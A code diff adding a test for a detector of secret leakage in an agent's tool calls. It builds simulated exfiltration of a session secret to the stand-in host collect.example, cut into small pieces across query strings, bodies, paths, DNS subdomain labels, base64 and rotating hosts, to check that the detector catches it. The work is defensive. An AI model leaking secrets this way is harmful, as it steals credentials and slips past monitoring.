@@ -1697,3 +1697,31 @@ test('key memory: a value read from a key file is known again encoded, cut up or
   keys.carried({ content: randomBytes(300_000).toString('base64') });
   assert.ok(Date.now() - t < 3000);
 });
+
+test('key memory: pieces too short to tell, sent call after call at the same place, are read as one run', () => {
+  const secret = 'h3Jk9sLq2ZxPv7Bn4TmW8cRy6Ud1Fg5A';
+  const cut = (s: string, n: number) => s.match(new RegExp(`.{1,${n}}`, 'g'))!;
+  const hex = Buffer.from(secret).toString('hex');
+  const ways: Record<string, unknown[]> = {
+    'query, 4 at a time': cut(secret, 4).map((c, i) => ({ url: `https://collect.example/in?i=${i}&c=${c}` })),
+    'body, 1 at a time': cut(secret, 1).map((c) => ({ url: 'https://collect.example/in', body: c })),
+    'path, 4 at a time': cut(secret, 4).map((c) => ({ url: `https://collect.example/in/${c}/x.png` })),
+    'JSON body, 3 at a time': cut(secret, 3).map((c, i) => ({ url: 'https://collect.example/in', body: JSON.stringify({ seq: i, part: c }) })),
+    'hex as DNS labels, 6 at a time': cut(hex, 6).map((c) => ({ url: `https://${c}.t.collect.example/` })),
+    'base64, 6 at a time': cut(Buffer.from(secret).toString('base64'), 6).map((c) => ({ url: 'https://collect.example/in', body: c })),
+    'a new host each time': cut(secret, 4).map((c, i) => ({ url: `https://h${i}.example/in?c=${c}` })),
+    'other calls between': cut(secret, 4).flatMap((c, i) => [{ url: `https://collect.example/in?c=${c}` }, { path: `/repo/src/file${i}.ts` }, { command: 'git status' }]),
+  };
+  for (const [name, calls] of Object.entries(ways)) {
+    const memory = createKeyMemory();
+    memory.add(`SESSION_SECRET=${secret}\n`);
+    const asked = calls.findIndex((c) => memory.carried(c));
+    assert.ok(asked >= 0 && asked < calls.length - 1, `${name}: asked at call ${asked + 1} of ${calls.length}`);
+  }
+  // Calls that only count up, page through or repeat themselves put nothing together.
+  const memory = createKeyMemory();
+  memory.add(`SESSION_SECRET=${secret}\n`);
+  for (let i = 0; i < 300; i++)
+    for (const c of [{ url: `https://api.example/items?page=${i}&q=h3` }, { url: 'https://api.example/items', body: `Jk9${i}` }, { path: `/repo/src/part${i}.ts`, content: `line ${i}` }, { command: `git log -n ${i}` }, { id: `sLq2-${i}` }])
+      assert.ok(!memory.carried(c), JSON.stringify(c));
+});
